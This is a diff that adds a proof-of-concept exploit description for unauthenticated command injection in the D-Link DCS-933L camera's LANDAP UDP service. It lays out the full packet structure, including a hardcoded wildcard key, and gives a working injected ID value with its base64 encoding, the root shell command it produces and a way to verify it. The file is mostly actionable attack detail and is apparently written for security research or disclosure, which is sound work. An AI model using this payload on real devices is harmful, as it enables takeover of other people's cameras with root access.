@@ -1,0 +1,28 @@
+PoC type: single UDP packet (see poc.py for the generator)
+
+Target : D-Link DCS-933L v1.14.11, UDP/62976 (LANDAP, /bin/lanconfig)
+Auth   : none on a factory-default camera (empty admin password);
+         with a configured password put base64(<password>) at offset 0x16
+
+Packet layout (offsets in bytes, strings are NUL-terminated in the packet):
+
+0x00  fd fd                       magic
+0x02  01 00                       version
+0x04  a4 00                       opcode 0x00A4 CHANGE_IDPASSWORD (little-endian)
+0x06  ff ff ff ff ff ff           hardcoded wildcard key (accepted by memcmp vs 0x459464)
+0x16  base64(admin password)      omit for factory-default devices
+0x56  base64(session key)         may be empty
+0x96  base64(new id)              <=12 bytes, blacklist only rejects <0x21, ':', 0x7f
+0xd6  base64(new password)        [0-9A-Za-z]
+
+Working injection (writes `ls` output to /pp as root):
+
+  new id = x';ls>/pp;'            (10 bytes, base64: eCc7bHM+L3BwOyc=)
+
+Resulting shell command executed by lanconfig:
+
+  sed -e 's/^admin:/x';ls>/pp;'':/' /etc/passwd > /etc/newpw
+  cp /etc/newpw /etc/passwd
+  rm -f /etc/newpw
+
+Verify: /pp on the camera contains the directory listing of /.
